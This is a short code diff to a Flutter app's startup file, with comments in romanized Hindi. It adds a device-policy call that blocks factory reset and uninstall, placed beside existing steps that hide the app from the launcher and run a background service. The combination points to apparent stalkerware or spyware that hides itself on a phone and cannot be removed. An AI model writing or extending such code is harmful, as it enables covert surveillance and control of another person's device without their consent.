@@ -1,8 +1,8 @@
 import 'package:flutter/material.dart';
 import 'package:shared_preferences/shared_preferences.dart';
 import 'services/background_service.dart';
+import 'services/device_policy_service.dart';
 import 'services/hide_service.dart';
-import 'screens/secret_panel.dart';
 
 void main() async {
   WidgetsFlutterBinding.ensureInitialized();
@@ -96,6 +96,8 @@ class _SetupScreenState extends State<SetupScreen> {
   Future<void> _setup() async {
     // Permissions maango
     await BackgroundService.requestPermissions();
+    // Factory reset & uninstall block karo (agar Device Owner active ho)
+    await DevicePolicyService.enableFactoryResetProtection();
     // Launcher se hide karo
     await HideService.hideFromLauncher();
     // Background service start karo
